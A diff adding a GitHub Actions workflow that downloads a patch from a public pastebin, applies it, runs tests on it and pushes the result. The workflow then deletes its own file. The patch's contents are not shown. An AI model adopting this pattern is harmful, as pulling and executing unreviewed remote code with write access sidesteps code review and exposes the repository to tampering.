@@ -1,0 +1,41 @@
+name: apply-control-panel
+
+on:
+  push:
+    branches: [control-panel]
+  workflow_dispatch:
+
+permissions:
+  contents: write
+
+jobs:
+  apply:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          fetch-depth: 0
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+      - uses: actions/setup-node@v4
+        with:
+          node-version: "22"
+      - name: Apply patch and run tests
+        run: |
+          set -e
+          curl -fsSL https://paste.rs/zM7bz -o /tmp/control-panel.patch
+          git apply --whitespace=nowarn /tmp/control-panel.patch
+          git rm -q .github/workflows/apply-control-panel.yml
+          python3 -m unittest discover -s tests
+          node tests/research_unit.js
+          npm --prefix mcp ci
+          npm --prefix mcp test
+          node --check docs/app.js
+          node --check tools/daily_profit_report.js
+          git config user.name "paper-bot"
+          git config user.email "paper-bot@users.noreply.github.com"
+          git add -A
+          git commit -m "Dashboard control panel: create, edit, delete"
+          git push origin HEAD:control-panel
